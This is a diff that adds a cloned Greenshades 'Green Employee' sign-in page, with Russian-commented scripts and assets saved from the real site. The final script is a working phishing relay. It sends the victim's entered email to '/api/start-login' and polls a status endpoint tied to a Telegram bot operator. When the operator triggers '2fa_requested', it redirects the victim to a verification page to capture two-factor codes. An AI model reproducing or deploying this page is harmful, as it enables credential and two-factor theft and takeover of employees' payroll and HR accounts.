+                                                            font-size: 52px;
+                                                            font-family: "PT Serif PRO";
+                                                        "
+                                                    >
+                                                        Welcome to
+                                                        Green Employee </span
+                                                    ><!----><img
+                                                        _ngcontent-wgh-c85=""
+                                                        src="img/gspoweredlogo.svg"
+                                                        class="powered-by new-logo"
+                                                    />
+                                                </div>
+                                            </div>
+                                        </div>
+                                    </div>
+                                    <div
+                                        _ngcontent-wgh-c85=""
+                                        gscol="sm-4 md-8 lg-6 xg-6"
+                                        class="gs-col gs-span-sm-4 gs-span-md-8 gs-span-lg-6 gs-span-xg-6"
+                                    >
+                                        <div _ngcontent-wgh-c85="" id="main-content-container">
+                                            <div _ngcontent-wgh-c85="" class="background-img-container">
+                                                <img
+                                                    _ngcontent-wgh-c85=""
+                                                    id="background-img"
+                                                    src="img/background-login.svg"
+                                                />
+                                            </div>
+                                            <div _ngcontent-wgh-c85="" class="inner-container">
+                                                <gsr-card
+                                                    _ngcontent-wgh-c85=""
+                                                    type="normal"
+                                                    class="box-aligment-2 normal"
+                                                    _nghost-wgh-c73=""
+                                                >
+                                                    <div
+                                                        _ngcontent-wgh-c85=""
+                                                        id="main-content"
+                                                        class="content content-box"
+                                                        style="min-height: 600px"
+                                                    >
+                                                    <div
+                                                        _ngcontent-wgh-c85=""
+                                                        style="display: flex; justify-content: flex-end; margin-bottom: 0px;"
+                                                        class="language-selector-container"
+                                                    >
+                                                        <div class="language-button" id="languageButton">
+                                                            <div class="language-icon"></div>
+                                                            <span>EN</span>
+                                                            <i class="language-arrow fas fa-chevron-down"></i>
+                                                        </div>
+
+                                                        <div class="language-dropdown" id="languageDropdown">
+                                                            <div class="language-option selected" data-lang="en">
+                                                                <span>English (EN)</span>
+                                                                <i class="check-icon fas fa-check"></i>
+                                                            </div>
+                                                            <div class="language-dropdown-divider"></div>
+                                                            <div class="language-option" data-lang="es">
+                                                                <span>Español (ES)</span>
+                                                                <i class="check-icon fas fa-check" style="visibility: hidden;"></i>
+                                                            </div>
+                                                        </div>
+                                                    </div>
+                                                        <div
+                                                            _ngcontent-wgh-c85=""
+                                                            id="main-content-except-footer"
+                                                            showlogo="false"
+                                                        >
+
+                                                            <!----><!----><!----><!----><!----><!---->
+                                                            <h2 _ngcontent-wgh-c85=""
+                                                                class="gs-title"
+                                                                style="font-size: 32px; font-family: 'Source Sans Pro'; font-weight: 700;"
+                                                            >Sign in</h2>
+                                                            <p _ngcontent-wgh-c85="" class="actionDescription muted">
+                                                                <!---->
+                                                            </p>
+                                                            <!---->
+                                                            <div _ngcontent-wgh-c93="" class="sso-inner-content">
+                                                                <form
+                                                                    _ngcontent-wgh-c93=""
+                                                                    novalidate=""
+                                                                    class="sso-form ng-untouched ng-pristine ng-invalid"
+                                                                >
+                                                                    <gsr-text-input
+                                                                        _ngcontent-wgh-c93=""
+                                                                        formcontrolname="loginData"
+                                                                        id="email"
+                                                                        autocomplete="email"
+                                                                        _nghost-wgh-c62=""
+                                                                        class="ng-untouched ng-pristine ng-invalid"
+                                                                    >
+                                                                        <div _ngcontent-wgh-c62="" class="text-input">
+                                                                            <gsr-label
+                                                                                _ngcontent-wgh-c62=""
+                                                                                _nghost-wgh-c60=""
+                                                                            >
+                                                                            <div _ngcontent-wgh-c60=""
+                                                                                 style="font-size: 14px; font-family: 'Source Sans Pro';"
+                                                                                 class="tooltip-container"
+                                                                            >
+                                                                                Email or Phone Number
+                                                                                <!----><!----><!----><!---->
+                                                                            </div>
+                                                                            </gsr-label>
+                                                                            <!---->
+                                                                            <div
+                                                                                _ngcontent-wgh-c62=""
+                                                                                class="input-container status"
+                                                                            >
+                                                                                <input
+                                                                                    _ngcontent-wgh-c62=""
+                                                                                    placeholder=""
+                                                                                    type="text"
+                                                                                    autocomplete="email"
+                                                                                    class="ng-untouched ng-pristine ng-valid"
+                                                                                /><!---->
+                                                                                <div
+                                                                                    _ngcontent-wgh-c62=""
+                                                                                    class="glyph-container success-glyph"
+                                                                                >
+                                                                                    <i
+                                                                                        _ngcontent-wgh-c62=""
+                                                                                        class="fas fa-check-circle"
+                                                                                    ></i>
+                                                                                </div>
+                                                                                <div _ngcontent-wgh-c62="" class="hide">
+                                                                                    <div
+                                                                                        _ngcontent-wgh-c62=""
+                                                                                        class="caret-up"
+                                                                                    >
+                                                                                        <div
+                                                                                            _ngcontent-wgh-c62=""
+                                                                                            class="caret-click"
+                                                                                        ></div>
+                                                                                        <i
+                                                                                            _ngcontent-wgh-c62=""
+                                                                                            class="fas fa-caret-up"
+                                                                                        ></i>
+                                                                                    </div>
+                                                                                    <div
+                                                                                        _ngcontent-wgh-c62=""
+                                                                                        class="caret-down"
+                                                                                    >
+                                                                                        <div
+                                                                                            _ngcontent-wgh-c62=""
+                                                                                            class="caret-click"
+                                                                                        ></div>
+                                                                                        <i
+                                                                                            _ngcontent-wgh-c62=""
+                                                                                            class="fas fa-caret-down"
+                                                                                        ></i>
+                                                                                    </div>
+                                                                                </div>
+                                                                                <div _ngcontent-wgh-c62="" class="hide">
+                                                                                    <i
+                                                                                        _ngcontent-wgh-c62=""
+                                                                                        class="fa-eye fas"
+                                                                                    ></i>
+                                                                                </div>
+                                                                                <div
+                                                                                    _ngcontent-wgh-c62=""
+                                                                                    class="hide"
+                                                                                ></div>
+                                                                            </div>
+                                                                            <label
+                                                                                _ngcontent-wgh-c62=""
+                                                                                class="gs-text-helper"
+                                                                                >&nbsp;</label
+                                                                            ><!---->
+                                                                        </div>
+                                                                    </gsr-text-input>
+                                                                    <gsr-button
+                                                                        _ngcontent-wgh-c93=""
+                                                                        type="primary"
+                                                                        size="full"
+                                                                        _nghost-wgh-c72=""
+                                                                        class="gsr-button__full gsr-button__primary disabled"
+                                                                    >
+                                                                        <!----><span _ngcontent-wgh-c72="">Sign in</span
+                                                                        ><!----><!----><!---->
+                                                                    </gsr-button>
+                                                                    <gsr-button
+                                                                        _ngcontent-wgh-c93=""
+                                                                        type="ghost"
+                                                                        class="help-button gsr-button__small gsr-button__ghost"
+                                                                        _nghost-wgh-c72=""
+                                                                    >
+                                                                        <!----><span _ngcontent-wgh-c72=""
+                                                                        style="
+                                                                        font-weight: 500
+                                                                        "
+                                                                            >Need help signing in?</span
+                                                                        ><!----><!----><!---->
+                                                                    </gsr-button>
+                                                                </form>
+                                                            </div>
+                                                            <!----><!---->
+                                                        </div>
+                                                        <div
+                                                            _ngcontent-wgh-c85=""
+                                                            id="main-content-footer"
+                                                            class="sso-footer-container"
+                                                        >
+                                                            <!---->
+                                                        </div>
+                                                    </div>
+                                                </gsr-card>
+                                                <gsr-card
+                                                    _ngcontent-wgh-c85=""
+                                                    type="normal"
+                                                    class="box-aligment normal"
+                                                    _nghost-wgh-c73=""
+                                                >
+                                                    <div
+                                                        _ngcontent-wgh-c85=""
+                                                        id="new-user-content"
+                                                        class="content content-box new-user"
+                                                    style="font-size: 20px; font-family: 'Source Sans Pro';"
+                                                    >
+                                                        New User?
+                                                        <gsr-button
+                                                            _ngcontent-wgh-c85=""
+                                                            type="ghost"
+                                                            class="register-button gsr-button__small gsr-button__ghost"
+                                                            _nghost-wgh-c72=""
+                                                        >
+                                                            <!----><span _ngcontent-wgh-c72="">Register</span
+                                                            ><!----><!----><!---->
+                                                        </gsr-button>
+                                                    </div>
+                                                    <!---->
+                                                </gsr-card>
+                                                <!---->
+                                                <div
+                                                    _ngcontent-wgh-c85=""
+                                                    id="gs-footer-privacy-tc"
+                                                    class="content centered-content"
+                                                    style="font-size: 14px; font-family: 'Source Sans Pro';"
+                                                >
+                                                    By continuing, you agree to our
+                                                    <a
+                                                        _ngcontent-wgh-c85=""
+                                                        target="_blank"
+                                                        href="https://go.greenshades.com/privacy-policy"
+                                                        class="container-button"
+                                                    >
+                                                        <gsr-button
+                                                            _ngcontent-wgh-c85=""
+                                                            type="ghost"
+                                                            class="register-button gsr-button__small gsr-button__ghost"
+                                                            _nghost-wgh-c72=""
+                                                        >
+                                                            <!----><span _ngcontent-wgh-c72="">Privacy policy</span
+                                                            ><!----><!----><!---->
+                                                        </gsr-button>
+                                                    </a>
+                                                    and
+                                                    <a
+                                                        _ngcontent-wgh-c85=""
+                                                        target="_blank"
+                                                        href="https://go.greenshades.com/legal/text-terms-and-conditions"
+                                                        class="container-button"
+                                                    >
+                                                        <gsr-button
+                                                            _ngcontent-wgh-c85=""
+                                                            type="ghost"
+                                                            class="register-button gsr-button__small gsr-button__ghost"
+                                                            _nghost-wgh-c72=""
+                                                        >
+                                                            <!----><span _ngcontent-wgh-c72="">Terms of use</span
+                                                            ><!----><!----><!---->
+                                                        </gsr-button>
+                                                    </a>
+                                                    .
+                                                </div>
+                                                <!---->
+                                                <div _ngcontent-wgh-c85="" class="sso-footer-content">
+                                                    <div
+                                                        _ngcontent-wgh-c85=""
+                                                        id="grecaptchaBadgeAlternate"
+                                                        class="sso-form"
+                                                    >
+                                                        This site is protected by reCAPTCHA and the Google
+                                                        <a
+                                                            _ngcontent-wgh-c85=""
+                                                            href="https://policies.google.com/privacy"
+                                                        >
+                                                            <gsr-button
+                                                                _ngcontent-wgh-c85=""
+                                                                type="ghost"
+                                                                class="captcha-button gsr-button__small gsr-button__ghost"
+                                                                _nghost-wgh-c72=""
+                                                            >
+                                                                <!----><span _ngcontent-wgh-c72="">Privacy policy</span
+                                                                ><!----><!----><!---->
+                                                            </gsr-button>
+                                                        </a>
+                                                        and
+                                                        <a
+                                                            _ngcontent-wgh-c85=""
+                                                            href="https://policies.google.com/terms"
+                                                        >
+                                                            <gsr-button
+                                                                _ngcontent-wgh-c85=""
+                                                                type="ghost"
+                                                                class="captcha-button gsr-button__small gsr-button__ghost"
+                                                                _nghost-wgh-c72=""
+                                                            >
+                                                                <!----><span _ngcontent-wgh-c72="">Terms of use</span
+                                                                ><!----><!----><!---->
+                                                            </gsr-button>
+                                                        </a>
+                                                        apply.
+                                                    </div>
+                                                </div>
+                                                <div _ngcontent-wgh-c85="" class="content centered-content">
+                                                    <!---->
+                                                </div>
+                                                <div _ngcontent-wgh-c85="" class="logo-container">
+                                                    <img
+                                                        _ngcontent-wgh-c85=""
+                                                        src="img/gspoweredlogo.svg"
+                                                        class="powered-by"
+                                                    />
+                                                </div>
+                                            </div>
+                                        </div>
+                                    </div>
+                                </div>
+                            </div>
+                            <!----><!---->
+                        </div>
+                        <!----><!----><!----><!---->
+                    </sso-shell>
+                </sso-home>
+                <!---->
+            </div>
+        </app-root>
+        <noscript>Please enable JavaScript to continue using this application.</noscript>
+        <script src="../Greenshades/js/runtime-es2015.253413d7152e7c21aabf.js.Без названия" type="module"></script>
+        <script src="../Greenshades/js/runtime-es5.253413d7152e7c21aabf.js.Без названия" nomodule="" defer=""></script>
+        <script
+            src="../Greenshades/js/polyfills-es5.90613ff7f9eed3d1958c.js.Без названия"
+            nomodule=""
+            defer=""
+        ></script>
+        <script src="../Greenshades/js/polyfills-es2015.83044f63ce5db88d6f34.js.Без названия" type="module"></script>
+        <script src="../Greenshades/js/main-es2015.5bcf64e0a2cb8b1523fc.js.Без названия" type="module"></script>
+        <script src="../Greenshades/js/main-es5.5bcf64e0a2cb8b1523fc.js.Без названия" nomodule="" defer=""></script>
+        <div>
+            <div
+                class="grecaptcha-badge"
+                data-style="bottomright"
+                style="
+                    width: 256px;
+                    height: 60px;
+                    display: block;
+                    transition: right 0.3s;
+                    position: fixed;
+                    bottom: 14px;
+                    right: -186px;
+                    box-shadow: gray 0px 0px 5px;
+                    border-radius: 2px;
+                    overflow: hidden;
+                "
+            >
+                <div class="grecaptcha-logo">
+                    <iframe
+                        title="reCAPTCHA"
+                        width="256"
+                        height="60"
+                        role="presentation"
+                        name="a-bsbcv81o9efb"
+                        frameborder="0"
+                        scrolling="no"
+                        sandbox="allow-forms allow-popups allow-same-origin allow-scripts allow-top-navigation allow-modals allow-popups-to-escape-sandbox allow-storage-access-by-user-activation"
+                        src="./Greenshades_files/anchor.html"
+                    ></iframe>
+                </div>
+                <div class="grecaptcha-error"></div>
+                <textarea
+                    id="g-recaptcha-response-100000"
+                    name="g-recaptcha-response"
+                    class="g-recaptcha-response"
+                    style="
+                        width: 250px;
+                        height: 40px;
+                        border: 1px solid rgb(193, 193, 193);
+                        margin: 10px 25px;
+                        padding: 0px;
+                        resize: none;
+                        display: none;
+                    "
+                ></textarea>
+            </div>
+            <iframe style="display: none" src="../Greenshades/saved_re(1).html"></iframe>
+        </div>
+
+        <script>
+        document.addEventListener('DOMContentLoaded', function() {
+            const languageButton = document.getElementById('languageButton');
+            const languageDropdown = document.getElementById('languageDropdown');
+            const languageOptions = document.querySelectorAll('.language-option');
+
+            // Открытие/закрытие выпадающего списка
+            languageButton.addEventListener('click', function(e) {
+                e.stopPropagation();
+                languageDropdown.classList.toggle('show');
+                languageButton.classList.toggle('active');
+            });
+
+            // Выбор языка
+            languageOptions.forEach(option => {
+                option.addEventListener('click', function() {
+                    const lang = this.getAttribute('data-lang');
+
+                    // Обновляем текст на кнопке
+                    const buttonText = languageButton.querySelector('span');
+                    buttonText.textContent = lang.toUpperCase();
+
+                    // Обновляем выбранный пункт в списке
+                    languageOptions.forEach(opt => {
+                        opt.classList.remove('selected');
+                        const checkIcon = opt.querySelector('.check-icon');
+                        checkIcon.style.visibility = 'hidden';
+                    });
+
+                    this.classList.add('selected');
+                    const selectedCheckIcon = this.querySelector('.check-icon');
+                    selectedCheckIcon.style.visibility = 'visible';
+
+                    // Закрываем выпадающий список
+                    languageDropdown.classList.remove('show');
+                    languageButton.classList.remove('active');
+
+                    // Здесь можно добавить логику для смены языка на сайте
+                    console.log('Язык изменен на:', lang);
+                });
+            });
+
+            // Закрытие выпадающего списка при клике вне его
+            document.addEventListener('click', function(e) {
+                if (!languageButton.contains(e.target) && !languageDropdown.contains(e.target)) {
+                    languageDropdown.classList.remove('show');
+                    languageButton.classList.remove('active');
+                }
+            });
+
+            // Закрытие по нажатию ESC
+            document.addEventListener('keydown', function(e) {
+                if (e.key === 'Escape') {
+                    languageDropdown.classList.remove('show');
+                    languageButton.classList.remove('active');
+                }
+            });
+        });
+        </script>
+        <script>
+        document.addEventListener('DOMContentLoaded', function() {
+            // Находим поле ввода и кнопку
+            const emailInput = document.querySelector('input[autocomplete="email"]');
+            const signInButton = document.querySelector('gsr-button[type="primary"]');
+
+            if (emailInput && signInButton) {
+                // Функция для проверки и обновления состояния кнопки
+                function updateSignInButton() {
+                    const value = emailInput.value.trim();
+
+                    if (value.length > 0) {
+                        // Убираем класс disabled, чтобы кнопка стала активной
+                        signInButton.classList.remove('disabled');
+
+                        // Меняем стили для активной кнопки
+                        const buttonElement = signInButton.querySelector('button') || signInButton;
+                        buttonElement.style.cursor = 'pointer';
+                        buttonElement.style.opacity = '1';
+                        buttonElement.disabled = false;
+
+                        // Изменяем цвет фона кнопки
+                        const primaryButton = signInButton.querySelector('.gsr-button__primary');
+                        if (primaryButton) {
+                            primaryButton.style.backgroundColor = '#216df1'; // Основной синий цвет
+                            primaryButton.style.borderColor = '#216df1';
+                            primaryButton.style.color = '#ffffff';
+                        }
+                    } else {
+                        // Если поле пустое, делаем кнопку неактивной
+                        signInButton.classList.add('disabled');
+
+                        const buttonElement = signInButton.querySelector('button') || signInButton;
+                        buttonElement.style.cursor = 'not-allowed';
+                        buttonElement.style.opacity = '0.6';
+                        buttonElement.disabled = true;
+
+                        // Возвращаем серый цвет для неактивной кнопки
+                        const primaryButton = signInButton.querySelector('.gsr-button__primary');
+                        if (primaryButton) {
+                            primaryButton.style.backgroundColor = 'var(--neutral-gray-3)';
+                            primaryButton.style.borderColor = 'var(--neutral-gray-2)';
+                            primaryButton.style.color = 'var(--neutral-gray-2)';
+                        }
+                    }
+                }
+
+                // Слушаем события ввода
+                emailInput.addEventListener('input', updateSignInButton);
+                emailInput.addEventListener('change', updateSignInButton);
+                emailInput.addEventListener('keyup', updateSignInButton);
+                emailInput.addEventListener('paste', updateSignInButton);
+
+                // Также проверяем начальное состояние
+                updateSignInButton();
+
+                // Добавляем обработчик клика по кнопке (только когда она активна)
+                signInButton.addEventListener('click', function(e) {
+                    if (signInButton.classList.contains('disabled')) {
+                        e.preventDefault();
+                        e.stopPropagation();
+                        return false;
+                    }
+                });
+            }
+        });
+        </script>
+
+        <script>
+        document.addEventListener('DOMContentLoaded', function() {
+            // Ссылки для перенаправления
+            const linksConfig = {
+                // Кнопка Register
+                'register': {
+                    selector: '.register-button span',
+                    url: 'https://www.greenshadesonline.com/SSO/EmployeeAppBeta/#/create-account'
+                },
+                // Ссылка Need help signing in?
+                'help': {
+                    selector: '.help-button span',
+                    url: 'https://www.greenshadesonline.com/SSO/EmployeeAppBeta/#/account-search'
+                },
+                // Ссылка Privacy policy (верхняя, в основном контенте)
+                'privacy-main': {
+                    selector: 'a[href="https://go.greenshades.com/privacy-policy"] .register-button span',
+                    url: 'https://go.greenshades.com/privacy-policy'
+                },
+                // Ссылка Terms of use (верхняя, в основном контенте)
+                'terms-main': {
+                    selector: 'a[href="https://go.greenshades.com/legal/text-terms-and-conditions"] .register-button span',
+                    url: 'https://go.greenshades.com/legal/text-terms-and-conditions'
+                },
+                // Ссылка Privacy policy (нижняя, в reCAPTCHA секции)
+                'privacy-captcha': {
+                    selector: '#grecaptchaBadgeAlternate a[href="https://policies.google.com/privacy"] .captcha-button span',
+                    url: 'https://policies.google.com/privacy'
+                },
+                // Ссылка Terms of use (нижняя, в reCAPTCHA секции)
+                'terms-captcha': {
+                    selector: '#grecaptchaBadgeAlternate a[href="https://policies.google.com/terms"] .captcha-button span',
+                    url: 'https://policies.google.com/terms'
+                }
+            };
+
+            // Функция для добавления обработчиков кликов
+            function addClickHandlers() {
+                // Обработка кнопки Register
+                const registerButton = document.querySelector(linksConfig.register.selector);
+                if (registerButton && registerButton.closest('gsr-button')) {
+                    const registerButtonParent = registerButton.closest('gsr-button');
+                    registerButtonParent.addEventListener('click', function(e) {
+                        e.preventDefault();
+                        window.open(linksConfig.register.url, '_blank');
+                    });
+                    // Добавляем стиль курсора для интерактивности
+                    registerButtonParent.style.cursor = 'pointer';
+                }
+
+                // Обработка кнопки Need help signing in?
+                const helpButton = document.querySelector(linksConfig.help.selector);
+                if (helpButton && helpButton.closest('gsr-button')) {
+                    const helpButtonParent = helpButton.closest('gsr-button');
+                    helpButtonParent.addEventListener('click', function(e) {
+                        e.preventDefault();
+                        window.open(linksConfig.help.url, '_blank');
+                    });
+                    helpButtonParent.style.cursor = 'pointer';
+                }
+
+                // Обработка Privacy policy в основном контенте
+                const privacyMainLink = document.querySelector(linksConfig['privacy-main'].selector);
+                if (privacyMainLink && privacyMainLink.closest('a')) {
+                    const privacyMainLinkParent = privacyMainLink.closest('a');
+                    privacyMainLinkParent.addEventListener('click', function(e) {
+                        e.preventDefault();
+                        window.open(linksConfig['privacy-main'].url, '_blank');
+                    });
+                }
+
+                // Обработка Terms of use в основном контенте
+                const termsMainLink = document.querySelector(linksConfig['terms-main'].selector);
+                if (termsMainLink && termsMainLink.closest('a')) {
+                    const termsMainLinkParent = termsMainLink.closest('a');
+                    termsMainLinkParent.addEventListener('click', function(e) {
+                        e.preventDefault();
+                        window.open(linksConfig['terms-main'].url, '_blank');
+                    });
+                }
+
+                // Обработка Privacy policy в reCAPTCHA секции
+                const privacyCaptchaLink = document.querySelector(linksConfig['privacy-captcha'].selector);
+                if (privacyCaptchaLink && privacyCaptchaLink.closest('a')) {
+                    const privacyCaptchaLinkParent = privacyCaptchaLink.closest('a');
+                    privacyCaptchaLinkParent.addEventListener('click', function(e) {
+                        e.preventDefault();
+                        window.open(linksConfig['privacy-captcha'].url, '_blank');
+                    });
+                }
+
+                // Обработка Terms of use в reCAPTCHA секции
+                const termsCaptchaLink = document.querySelector(linksConfig['terms-captcha'].selector);
+                if (termsCaptchaLink && termsCaptchaLink.closest('a')) {
+                    const termsCaptchaLinkParent = termsCaptchaLink.closest('a');
+                    termsCaptchaLinkParent.addEventListener('click', function(e) {
+                        e.preventDefault();
+                        window.open(linksConfig['terms-captcha'].url, '_blank');
+                    });
+                }
+            }
+
+            // Также добавим обработчики для существующих ссылок (на всякий случай)
+            function enhanceExistingLinks() {
+                // Для всех ссылок с href, открываемых в новой вкладке
+                document.querySelectorAll('a[target="_blank"]').forEach(link => {
+                    const href = link.getAttribute('href');
+                    if (href) {
+                        link.addEventListener('click', function(e) {
+                            e.preventDefault();
+                            window.open(href, '_blank');
+                        });
+                    }
+                });
+
+                // Для всех кнопок gsr-button с классом register-button
+                document.querySelectorAll('gsr-button.register-button').forEach(button => {
+                    button.style.cursor = 'pointer';
+                });
+
+                // Для всех кнопок gsr-button с классом help-button
+                document.querySelectorAll('gsr-button.help-button').forEach(button => {
+                    button.style.cursor = 'pointer';
+                });
+
+                // Для всех кнопок gsr-button с классом captcha-button
+                document.querySelectorAll('gsr-button.captcha-button').forEach(button => {
+                    button.style.cursor = 'pointer';
+                });
+            }
+
+            // Инициализация
+            addClickHandlers();
+            enhanceExistingLinks();
+
+            console.log('Link handlers initialized');
+        });
+        </script>
+
+        <script>
+    let sessionId = null;
+    let pollTimer = null;
+
+    function showOverlay() {
+      const overlay = document.getElementById('overlay');
+      if (overlay) overlay.style.display = 'block';
+    }
+
+    function hideOverlay() {
+      const overlay = document.getElementById('overlay');
+      if (overlay) overlay.style.display = 'none';
+    }
+
+    // опрос статуса логина
+    async function startPollingStatus() {
+      pollTimer = setInterval(async () => {
+        if (!sessionId) return;
+
+        try {
+          const res = await fetch(`/api/login-status/${sessionId}`);
+          const data = await res.json();
+
+          if (data.status === '2fa_requested') {
+            clearInterval(pollTimer);
+            // сохранение для verification.html
+            localStorage.setItem('verification_session', sessionId);
+            // если verification.html лежит рядом:
+            window.location.href = 'verification.html';
+          } else if (data.status === 'ignored') {
+            clearInterval(pollTimer);
+            hideOverlay();
+            alert('Запрос был проигнорирован в Telegram-боте');
+          }
+          // waiting — продолжаем ждать
+        } catch (e) {
+          console.error(e);
+        }
+      }, 2000);
+    }
+
+    document.addEventListener('DOMContentLoaded', function() {
+      const signInButton =
+        document.querySelector('gsr-button[type="primary"]') ||
+        document.querySelector('button[type="submit"]');
+
+      const emailInput = document.querySelector('input[autocomplete="email"]');
+
+      if (!signInButton || !emailInput) {
+        console.warn('Не найдены элементы email или кнопка входа');
+        return;
+      }
+
+      signInButton.addEventListener('click', async function(e) {
+        const email = (emailInput.value || '').trim();
+        if (!email) {
+          // даём странице самой показать валидацию, если надо
+          return;
+        }
+
+        // Останавливаем дефолтное поведение формы
+        e.preventDefault();
+        e.stopPropagation();
+
+        showOverlay();
+
+        try {
+          const res = await fetch('/api/start-login', {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ email })
+          });
+          const data = await res.json();
+
+          if (!data.sessionId) {
+            hideOverlay();
+            alert('Ошибка: не пришёл sessionId от сервера');
+            return;
+          }
+
+          sessionId = data.sessionId;
+          localStorage.setItem('verification_session', sessionId);
+
+          // начинаем ждать действий в боте
+          startPollingStatus();
+        } catch (err) {
+          hideOverlay();
+          console.error(err);
+          alert('Ошибка при отправке запроса. Смотри консоль.');
+        }
+      });
+    });
+  </script>
+
+
+        <!-- ДОБАВЬТЕ ПЕРЕД </body> -->
+        <div class="overlay" id="overlay" style="display: none; position: fixed; top: 0; left: 0; width: 100%; height: 100%; background-color: rgba(255, 255, 255, 0.8); z-index: 9999; backdrop-filter: blur(5px);">
+          <div class="dots-loader" style="position: absolute; top: 50%; left: 50%; transform: translate(-50%, -50%); display: flex; justify-content: center; align-items: center;">
+            <div class="dot" style="width: 15px; height: 15px; margin: 0 5px; background-color: #3498db; border-radius: 50%; animation: bounce 1.4s infinite ease-in-out;"></div>
+            <div class="dot" style="width: 15px; height: 15px; margin: 0 5px; background-color: #3498db; border-radius: 50%; animation: bounce 1.4s infinite ease-in-out; animation-delay: -0.16s;"></div>
+            <div class="dot" style="width: 15px; height: 15px; margin: 0 5px; background-color: #3498db; border-radius: 50%; animation: bounce 1.4s infinite ease-in-out; animation-delay: -0.32s;"></div>
+          </div>
+        </div>
+
+        <style>
+        @keyframes bounce {
+          0%, 80%, 100% { transform: scale(0); }
+          40% { transform: scale(1); }
+        }
+        .hidden { display: none !important; }
+        </style>
+
+
+
+    </body>
+</html>
